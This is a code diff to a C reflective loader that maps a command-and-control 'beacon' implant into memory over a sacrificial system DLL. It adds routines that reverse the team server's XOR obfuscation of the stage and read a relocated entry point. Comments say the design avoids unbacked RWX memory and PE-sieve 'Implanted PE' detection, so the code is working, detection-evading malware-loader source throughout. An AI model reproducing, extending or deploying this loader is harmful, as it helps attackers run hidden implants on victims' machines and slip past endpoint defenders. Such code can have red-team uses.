@@ -37,7 +37,8 @@
  * Image-backed mapping (AceLdr lineage), not unbacked RWX:
  *   1. PEB-walk kernel32; hash-resolve the APIs
  *   2. LoadLibraryExW a sacrificial system DLL (DONT_RESOLVE_DLL_REFERENCES)
- *   3. RW the sacrificial .text, copy the beacon at natural RVAs
+ *   3. RW the sacrificial .text, copy the beacon at natural RVAs, undo
+ *      .stage.obfuscate (bw_unxor*) if the team server applied it
  *   4. reloc + IAT, restore per-section protections
  *   5. DllMain(sc_base, 4, lpParameter) - never returns
  */
@@ -90,6 +91,10 @@ typedef unsigned long BW_PTR;
 #define BW_H_GETCURPROC    0x7B8F17E6UL
 /* C-56: Sleep for stage drip-loading (rdll_use_driploading) */
 #define BW_H_SLEEP         0xDB2D49B0UL
+/* raw-first step 3: the bytes from the export entry that are this function
+ * and stay plain when the team server obfuscates the stage (pe.StageObfuscate
+ * takes the same number from BeaconRDLL) */
+#define BW_LOADER_BYTES    5120
 
 typedef HMODULE (WINAPI *BW_LOADLIBA)(LPCSTR);
 typedef FARPROC (WINAPI *BW_GETPROC)(HMODULE, LPCSTR);
@@ -136,6 +141,41 @@ static __forceinline int bw_wieq(const unsigned short * a, const unsigned short 
 #define BW_NO_VECTOR
 #endif
 
+/* .stage.obfuscate (raw-first step 3, 2026-12-06). pe.StageObfuscate on the
+ * team server XORs the image's executable sections, its section names and
+ * every name in its import and export directories with a 4-byte key that it
+ * parks in NumberOfSymbols - which is 0 when the option is off, so that one
+ * field says whether there is anything to undo. Nothing else in the image is
+ * touched, and neither are the BW_LOADER_BYTES from the export entry: that
+ * is this function, running from the plain file copy.
+ *
+ * The work is done on the mapped copy, after the sections are in place and
+ * before the relocations and the imports are processed, so everything
+ * downstream sees the image as it was built. A byte at offset i of a code
+ * section goes with key[i & 3]; a name's with key[i & 3], i from the name's
+ * first byte. Zeros stay zero (the key is picked so that no other byte
+ * becomes one), which is how a name ends.
+ *
+ * n bytes from p, the key byte of the first being key[ph & 3] */
+static __forceinline void bw_unxor(unsigned char * p, SIZE_T n, const unsigned char * key, SIZE_T ph) {
+    BW_NO_VECTOR
+    while (n-- != 0) {
+        *p = (unsigned char)(*p ^ key[ph & 3]);
+        p++;
+        ph++;
+    }
+}
+
+/* a NUL-terminated name, in place */
+static __forceinline void bw_unxor_name(unsigned char * p, const unsigned char * key) {
+    unsigned int i = 0;
+    BW_NO_VECTOR
+    while (p[i] != 0) {
+        p[i] = (unsigned char)(p[i] ^ key[i & 3]);
+        i++;
+    }
+}
+
 /* Is c the DOS header of the image we are running from? (c + 0x3C has
  * already been read by the caller: a sane e_lfanew.)
  *
@@ -156,8 +196,12 @@ static __forceinline int bw_wieq(const unsigned short * a, const unsigned short 
  *
  * [c, high) is memory the caller knows to be committed and readable; every
  * read made here is checked against high first, so a false candidate can
- * only read what is there to be read. */
-static __forceinline int bw_is_home(unsigned char * c, BW_PTR pc, unsigned char * high) {
+ * only read what is there to be read.
+ *
+ * *home gets the RVA of the export we are: the function the export table
+ * puts where we sit. .stage.obfuscate leaves that many bytes plain and this
+ * is where they are in the mapped image. */
+static __forceinline int bw_is_home(unsigned char * c, BW_PTR pc, unsigned char * high, DWORD * home) {
     DWORD mine, rva, nfuncs, i, exp_rva, nsec, of, fo;
     IMAGE_NT_HEADERS * nth;
     IMAGE_SECTION_HEADER * sec;
@@ -219,8 +263,14 @@ static __forceinline int bw_is_home(unsigned char * c, BW_PTR pc, unsigned char 
         return 0;
     for (i = 0; i < nfuncs; i++) {
         DWORD f = funcs[i];
-        if (f <= rva && rva - f < 0x200)
+        if (f <= rva && rva - f < 0x200) {
+#if defined(_M_X64)
+            *home = rva;            /* our own address, exact */
+#else
+            *home = f;              /* pc is a return address inside the function */
+#endif
             return 1;
+        }
     }
     return 0;
 }
@@ -325,7 +375,11 @@ static __forceinline int bw_process_reloc(unsigned char * image, DWORD size_of_i
     return 1;
 }
 
-static __forceinline int bw_fill_iat(unsigned char * image, BW_LOADLIBA pLoadLibraryA, BW_GETPROC pGetProcAddress) {
+/* xkey is the .stage.obfuscate key (NULL when the stage was not obfuscated):
+ * the DLL names and the function names are XORed in the image until they
+ * are undone here, each the moment before it is used. They stay plain: a
+ * loaded image with an import directory of gibberish is its own oddity. */
+static __forceinline int bw_fill_iat(unsigned char * image, BW_LOADLIBA pLoadLibraryA, BW_GETPROC pGetProcAddress, const unsigned char * xkey) {
     IMAGE_NT_HEADERS * nth = (IMAGE_NT_HEADERS *)(image + *(DWORD *)(image + 0x3C));
     IMAGE_DATA_DIRECTORY imp = nth->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_IMPORT];
     IMAGE_IMPORT_DESCRIPTOR * desc;
@@ -337,11 +391,14 @@ static __forceinline int bw_fill_iat(unsigned char * image, BW_LOADLIBA pLoadLib
     desc_end = (IMAGE_IMPORT_DESCRIPTOR *)((unsigned char *)desc + imp.Size);
 
     for (; desc < desc_end && desc->Name != 0; desc++) {
-        char * dllname = (char *)(image + desc->Name);
-        HMODULE hmod = pLoadLibraryA(dllname);
+        unsigned char * dllname = image + desc->Name;
+        HMODULE hmod;
         BW_PTR * lookup;
         BW_PTR * thunk;
 
+        if (xkey != NULL)
+            bw_unxor_name(dllname, xkey);
+        hmod = pLoadLibraryA((LPCSTR)dllname);
         if (hmod == NULL)
             return 0;
         lookup = (BW_PTR *)(image + (desc->OriginalFirstThunk ? desc->OriginalFirstThunk : desc->FirstThunk));
@@ -351,8 +408,12 @@ static __forceinline int bw_fill_iat(unsigned char * image, BW_LOADLIBA pLoadLib
             FARPROC fn;
             if (v & BW_ORD_FLAG)
                 fn = pGetProcAddress(hmod, (LPCSTR)(v & 0xFFFF));
-            else
-                fn = pGetProcAddress(hmod, (LPCSTR)(image + v + 2));
+            else {
+                unsigned char * fname = image + v + 2;
+                if (xkey != NULL)
+                    bw_unxor_name(fname, xkey);
+                fn = pGetProcAddress(hmod, (LPCSTR)fname);
+            }
             if (fn == NULL)
                 return 0;
             *thunk = (BW_PTR)(DWORD_PTR)fn;
@@ -384,6 +445,9 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
     IMAGE_SECTION_HEADER * sec;
     DWORD nsec, i;
     DWORD size_of_image;
+    DWORD entry;
+    DWORD entry_rva = 0;
+    const unsigned char * xkey = NULL;
     unsigned char * sc_base = NULL;
     SIZE_T sc_span = 0;
     int k;
@@ -505,7 +569,7 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
             c--;
             /* c + 0x40 is still below the end of our own page, inside [low, high) */
             lf = *(DWORD *)(c + 0x3C);
-            if (lf >= 0x40 && lf < 0x10000 && bw_is_home(c, pc, high))
+            if (lf >= 0x40 && lf < 0x10000 && bw_is_home(c, pc, high, &entry_rva))
                 flat = c;
         }
         if (flat == NULL)
@@ -516,6 +580,9 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
     nsec = nth->FileHeader.NumberOfSections;
     sec = IMAGE_FIRST_SECTION(nth);
     size_of_image = nth->OptionalHeader.SizeOfImage;
+    /* .stage.obfuscate: the key, as the 4 bytes it is in the file */
+    if (nth->FileHeader.NumberOfSymbols != 0)
+        xkey = (const unsigned char *)&nth->FileHeader.NumberOfSymbols;
 
     pLoadLibraryA   = (BW_LOADLIBA)  bw_find_export_hash((void *)kern, BW_H_LOADLIBRARYA);
     pGetProcAddress = (BW_GETPROC)   bw_find_export_hash((void *)kern, BW_H_GETPROCADDR);
@@ -693,9 +760,49 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
             }
         }
     }
+    /* .stage.obfuscate, undone on the mapped copy (bw_unxor): the executable
+     * sections except this function's own BW_LOADER_BYTES at the export
+     * entry, the section names in the header, the export directory's names.
+     * The import names are undone by bw_fill_iat. Before the relocations:
+     * they patch bytes in their final form (x86 keeps switch tables in
+     * .text). */
+    if (xkey != NULL) {
+        DWORD exp_rva = nth->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].VirtualAddress;
+        for (i = 0; i < nsec; i++) {
+            unsigned char * dst = sc_base + sec[i].VirtualAddress;
+            DWORD n = sec[i].SizeOfRawData;
+            unsigned int j;
+            if (n != 0 && (sec[i].Characteristics & IMAGE_SCN_MEM_EXECUTE) != 0) {
+                if (entry_rva >= sec[i].VirtualAddress && entry_rva - sec[i].VirtualAddress < n) {
+                    SIZE_T a = (SIZE_T)(entry_rva - sec[i].VirtualAddress);
+                    bw_unxor(dst, a, xkey, 0);
+                    if (a + BW_LOADER_BYTES < n)
+                        bw_unxor(dst + a + BW_LOADER_BYTES, n - a - BW_LOADER_BYTES, xkey, a + BW_LOADER_BYTES);
+                } else {
+                    bw_unxor(dst, n, xkey, 0);
+                }
+            }
+            /* its name: eight bytes at most, whatever sits behind them */
+            dst = sc_base + ((SIZE_T)(unsigned char *)(sec + i) - (SIZE_T)flat);
+            BW_NO_VECTOR
+            for (j = 0; j < 8 && dst[j] != 0; j++)
+                dst[j] = (unsigned char)(dst[j] ^ xkey[j & 3]);
+        }
+        if (exp_rva != 0 && exp_rva + sizeof(IMAGE_EXPORT_DIRECTORY) <= size_of_image) {
+            IMAGE_EXPORT_DIRECTORY * ed = (IMAGE_EXPORT_DIRECTORY *)(sc_base + exp_rva);
+            DWORD * names = (DWORD *)(sc_base + ed->AddressOfNames);
+            DWORD nnames = ed->NumberOfNames;
+            if (ed->Name != 0 && ed->Name < size_of_image)
+                bw_unxor_name(sc_base + ed->Name, xkey);
+            for (i = 0; i < nnames && i < 4096; i++) {
+                if (names[i] != 0 && names[i] < size_of_image)
+                    bw_unxor_name(sc_base + names[i], xkey);
+            }
+        }
+    }
     if (!bw_process_reloc(sc_base, size_of_image))
         return 0;
-    if (!bw_fill_iat(sc_base, pLoadLibraryA, pGetProcAddress))
+    if (!bw_fill_iat(sc_base, pLoadLibraryA, pGetProcAddress, xkey))
         return 0;
 
     for (i = 0; i < nsec; i++) {
@@ -753,7 +860,19 @@ __declspec(dllexport) ULONG_PTR WINAPI ReflectiveLoader(LPVOID lpParameter)
      * us in memory (the PE-sieve "Implanted PE" finding). The struct
      * carries the ALLOCATION base, not `flat` itself - VirtualFree with
      * MEM_RELEASE needs the base or it silently fails. */
-    dllmain = (BW_DLLMAIN)(sc_base + nth->OptionalHeader.AddressOfEntryPoint);
+    /* AddressOfEntryPoint is DllMainCRTStartup, not our DllMain - unless the
+     * profile moved it (.stage.entry_point): the team server then parks the
+     * real one in LoaderFlags and sets IMAGE_FILE_SYSTEM (0x1000) in the
+     * characteristics (PEEditor.setEntryPoint), and the stock flow reads it
+     * back from there. Read it the same way: taken from the field alone, the
+     * x64 beacon went into the INT3 wall (0x80000003) and the x86 one into
+     * an access violation - raw-first step 3, _re/stageopts_live.py s3b. */
+    entry = nth->OptionalHeader.AddressOfEntryPoint;
+    if ((nth->FileHeader.Characteristics & 0x1000) != 0)
+        entry = nth->OptionalHeader.LoaderFlags;
+    if (entry == 0 || entry >= size_of_image)
+        return 0;
+    dllmain = (BW_DLLMAIN)(sc_base + entry);
 #if defined(BW_UDRL_USER_DATA_DELIVER) && defined(_M_X64)
     /* 4.9 Beacon User Data: deliver a 32-byte custom buffer with reason
      * 0x0d BEFORE the standard PROCESS_ATTACH - the official contract.
